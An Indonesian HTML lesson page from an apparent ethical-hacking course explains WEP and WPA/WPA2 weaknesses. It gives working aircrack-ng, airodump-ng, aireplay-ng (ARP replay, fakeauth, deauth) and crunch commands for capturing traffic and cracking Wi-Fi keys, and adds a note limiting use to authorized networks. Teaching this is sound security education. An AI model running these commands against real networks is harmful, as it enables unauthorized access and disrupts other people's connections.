@@ -1,0 +1,192 @@
+<!doctype html>
+<html lang="id">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width,initial-scale=1">
+  <title>Wireless Attack — Ethical Hacking Academy</title>
+  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@300;400;600;700&display=swap" rel="stylesheet">
+  <meta name="description" content="Materi Wireless Attack: WEP vs WPA, metode serangan, langkah praktis dengan aircrack/airodump/aireplay, dan wordlist." />
+  <style>
+    :root{--bg:#060709;--panel:#0e1418;--muted:#9aa4ad;--accent:#7c3aed;--accent-2:#06b6d4}
+    *{box-sizing:border-box}
+    body{margin:0;font-family:Inter,system-ui,Arial,sans-serif;background:linear-gradient(180deg,var(--bg),#041018);color:#e9f0f7;padding:28px}
+    .container{max-width:980px;margin:0 auto}
+    header{display:flex;align-items:center;gap:14px;margin-bottom:18px}
+    .logo{width:52px;height:52px;border-radius:10px;background:linear-gradient(135deg,var(--accent),var(--accent-2));display:flex;align-items:center;justify-content:center;color:#071019;font-weight:800}
+    h1{margin:0;font-size:22px}
+    .muted{color:var(--muted)}
+    .card{background:linear-gradient(180deg,rgba(255,255,255,0.02),transparent);border:1px solid rgba(255,255,255,0.03);padding:18px;border-radius:12px;margin-bottom:14px}
+    h2{margin:0 0 8px}
+    h3{margin:8px 0}
+    p.lead{color:var(--muted);margin:6px 0 12px}
+    ul{color:var(--muted);margin:8px 0 12px 20px}
+    pre{background:#07121b;color:#dbeafe;padding:12px;border-radius:8px;overflow:auto}
+    code{background:rgba(255,255,255,0.02);padding:2px 6px;border-radius:6px}
+    aside.note{background:rgba(124,58,237,0.05);border-left:4px solid rgba(124,58,237,0.14);padding:10px;border-radius:8px;color:var(--muted);margin-bottom:12px}
+    .grid{display:grid;grid-template-columns:1fr 320px;gap:18px}
+    aside .card{position:sticky;top:24px}
+    .kbd{background:rgba(255,255,255,0.03);padding:6px 8px;border-radius:6px;font-weight:700}
+    a.btn{display:inline-block;background:linear-gradient(90deg,var(--accent),var(--accent-2));color:#071019;padding:10px 14px;border-radius:8px;text-decoration:none;font-weight:700}
+    footer{text-align:center;color:var(--muted);margin-top:20px;font-size:13px}
+    @media (max-width:980px){.grid{grid-template-columns:1fr}aside .card{position:static}}
+  </style>
+</head>
+<body>
+  <div class="container">
+    <header>
+      <div class="logo">👁️‍🗨️</div>
+      <div>
+        <h1>Wireless Attack</h1>
+        <div class="muted">WEP vs WPA</div>
+      </div>
+    </header>
+
+    <main class="grid">
+      <section>
+        <div class="card">
+          <aside class="note">🚪 <strong>Jaringan WiFi (WEP vs WPA)</strong></aside>
+          <h2>🔸 Apa Itu Enkripsi WiFi?</h2>
+          <p class="lead">Enkripsi adalah cara router menyembunyikan isi data agar tidak bisa dibaca sembarangan. Ada dua jenis utama:</p>
+          <ul>
+            <li><strong>WEP</strong> – <em>Wired Equivalent Privacy</em> (lama, tidak aman)</li>
+            <li><strong>WPA / WPA2</strong> – <em>Wi‑Fi Protected Access</em> (lebih modern dan aman)</li>
+          </ul>
+          <p class="muted">Kamu <strong>tidak bisa membaca isi data terenkripsi</strong> tanpa tahu <strong>password‑nya</strong>.</p>
+        </div>
+
+        <div class="card">
+          <h2>🧠 Cara Dasar Kerja Internet (Sederhana)</h2>
+          <p>Alur singkat akses internet:</p>
+          <ul>
+            <li><strong>Device</strong> mengirim permintaan ke <strong>router</strong></li>
+            <li>Router meneruskan ke <strong>internet</strong></li>
+            <li>Internet merespons ke <strong>router</strong></li>
+            <li>Router kirim jawaban ke <strong>device</strong></li>
+          </ul>
+          <p class="muted">Tanpa password WiFi, kamu <strong>tidak bisa ikut</strong> komunikasi ini.</p>
+        </div>
+
+        <div class="card">
+          <aside class="note">🔐 <strong>Apa Itu WEP?</strong></aside>
+          <h2>📎 Kenapa WEP Tidak Aman?</h2>
+          <ul>
+            <li>WEP menggunakan enkripsi yang <strong>lemah dan usang</strong>.</li>
+            <li>Enkripsi bergantung pada <strong>password</strong> dan <strong>IV (Initialization Vector)</strong>.</li>
+            <li>IV hanya <strong>24‑bit</strong> sehingga akan <strong>berulang</strong> dan dapat ditangkap.</li>
+            <li>IV dikirim terbuka — dapat ditangkap dengan <code>airodump‑ng</code>.</li>
+          </ul>
+        </div>
+
+        <div class="card">
+          <h2>🧪 Cara Membobol WEP (Ringkas)</h2>
+          <h3>Langkah logis</h3>
+          <ol>
+            <li>Tangkap banyak IV dengan <code>airodump‑ng</code></li>
+            <li>Semakin banyak IV (5.000–20.000), peluang menebak password meningkat</li>
+            <li>Gunakan <code>aircrack‑ng</code> untuk menganalisis pola IV dan menebak password</li>
+          </ol>
+          <p class="muted">Dasarnya: IV yang terekspos + statistik memungkinkan recovery key stream.</p>
+
+          <h3>Ilustrasi singkat</h3>
+          <p>Device → paket + IV → Router (keduanya tahu password). Kita mengintip IV dan setelah mengumpulkan cukup contoh, <code>aircrack‑ng</code> dapat menebak password.</p>
+        </div>
+
+        <div class="card">
+          <h2>🧷 Syarat Awal & Persiapan</h2>
+          <ul>
+            <li>USB WiFi Adapter dengan dukungan <em>monitor mode</em> dan <em>packet injection</em></li>
+            <li>Adapter sudah di‑<em>attach</em> ke VM sebagai <em>USB passthrough</em> (mis: <code>wlan0mon</code>)</li>
+            <li>Target menggunakan <strong>WEP</strong></li>
+          </ul>
+        </div>
+
+        <div class="card">
+          <h2>🔎 Langkah Praktis WEP</h2>
+          <h3>1) Dapatkan informasi target</h3>
+          <pre>airodump-ng wlan0mon</pre>
+          <p class="muted">Lihat daftar WiFi, pastikan target memakai WEP, dan perhatikan kolom <code>#Data</code>.</p>
+
+          <h3>2) Tangkap data target</h3>
+          <pre>airodump-ng --bssid [BSSID] --channel [CH] --write [file] wlan0mon</pre>
+
+          <h3>3) (Opsional) Mempercepat pengumpulan IV</h3>
+          <pre>aireplay-ng --arpreplay -b [BSSID] -h [MAC_KAMU] wlan0mon
+# atau
+aireplay-ng --fakeauth 0 -a [BSSID] -h [MAC_KAMU] wlan0mon</pre>
+
+          <h3>4) Crack</h3>
+          <pre>aircrack-ng [file].cap</pre>
+
+          <p class="muted">Jika cukup IV, <code>aircrack‑ng</code> akan menampilkan <strong>KEY FOUND!</strong> dengan key hex.</p>
+        </div>
+
+        <div class="card">
+          <h2>🔐 WPA / WPA2 — Konsep & Serangan</h2>
+          <aside class="note">🔒 <strong>Apa Itu WPA/WPA2?</strong></aside>
+          <p>WPA/WPA2 menggunakan protokol yang lebih kuat (TKIP/AES) dan tidak rentan terhadap serangan statistik sederhana seperti WEP. Untuk menyerang, biasanya digunakan <strong>capture handshake</strong> + <strong>dictionary/wordlist attack</strong>.</p>
+
+          <h3>4‑Way Handshake (konsep)</h3>
+          <p>Saat perangkat terhubung, terjadi 4 pertukaran pesan untuk membuktikan pengetahuan password tanpa mengirimkannya secara langsung. Attacker dapat merekam handshake lalu mencoba mencocokkan dengan tebakan password dari wordlist.</p>
+
+          <h3>Strategi attack singkat</h3>
+          <ul>
+            <li>Capture handshake pasif atau paksa reconnect dengan <code>aireplay‑ng --deauth</code></li>
+            <li>Gunakan <code>aircrack‑ng</code> dengan wordlist untuk mencari kecocokan</li>
+          </ul>
+        </div>
+
+        <div class="card">
+          <h2>🔍 Langkah Praktis WPA/WPA2 (Ringkas)</h2>
+          <ol>
+            <li>Jalankan <code>airodump-ng wlan0mon</code> dan tentukan target</li>
+            <li>Tangkap ke file: <code>airodump-ng --bssid [BSSID] --channel [CH] --write [file] wlan0mon</code></li>
+            <li>Paksa deauth untuk menangkap handshake (opsional):
+              <pre>aireplay-ng --deauth 5 -a [BSSID] -c [STATION] wlan0mon</pre>
+            </li>
+            <li>Tunggu muncul: <code>WPA handshake: [BSSID]</code> pada airodump</li>
+            <li>Gunakan wordlist dengan <code>aircrack-ng [file].cap -w [wordlist]</code></li>
+          </ol>
+        </div>
+
+        <div class="card">
+          <h2>📖 Wordlist & Crunch</h2>
+          <p>Wordlist adalah daftar tebakan password. <code>crunch</code> dapat menghasilkan wordlist custom:</p>
+          <pre>crunch [min] [max] [charset] -o [nama_file]
+# contoh
+crunch 8 9 xyz123 -o wordlistku</pre>
+          <p class="muted">Hati‑hati: kombinasi besar menghasilkan file sangat besar. Gunakan charset dan panjang yang realistis.</p>
+
+          <h3>Crack dengan aircrack</h3>
+          <pre>aircrack-ng [handshake].cap -w [wordlist]</pre>
+          <p class="muted">Jika cocok, akan muncul <code>KEY FOUND!</code> dengan password.</p>
+        </div>
+
+        <div class="card">
+          <h2>⚠️ Catatan Etika & Legal</h2>
+          <ul>
+            <li>Hanya melakukan pengujian pada jaringan yang Anda miliki atau dengan izin eksplisit.</li>
+            <li>Deauthentication adalah bentuk DoS kecil — gunakan hati‑hati dan batasi paket.</li>
+            <li>Materi ini untuk tujuan pembelajaran etis saja.</li>
+          </ul>
+        </div>
+      </section>
+
+      <aside>
+        <div class="card">
+          <h3>Ringkasan Cepat</h3>
+          <ul>
+            <li>WEP rentan karena IV yang repetitif — kumpulkan banyak IV lalu gunakan <code>aircrack‑ng</code>.</li>
+            <li>WPA/WPA2 memerlukan capture handshake + wordlist attack.</li>
+            <li>Selalu gunakan adapter yang mendukung monitor mode dan packet injection.</li>
+          </ul>
+          <div style="margin-top:12px"><a class="btn" href="../home.html">Kembali ke Materi Lab</a></div>
+        </div>
+      </aside>
+    </main>
+
+    <footer>
+      &copy; 2025 Ethical Hacking Academy — Hanya untuk pembelajaran etis
+    </footer>
+  </div>
+</body>
+</html>
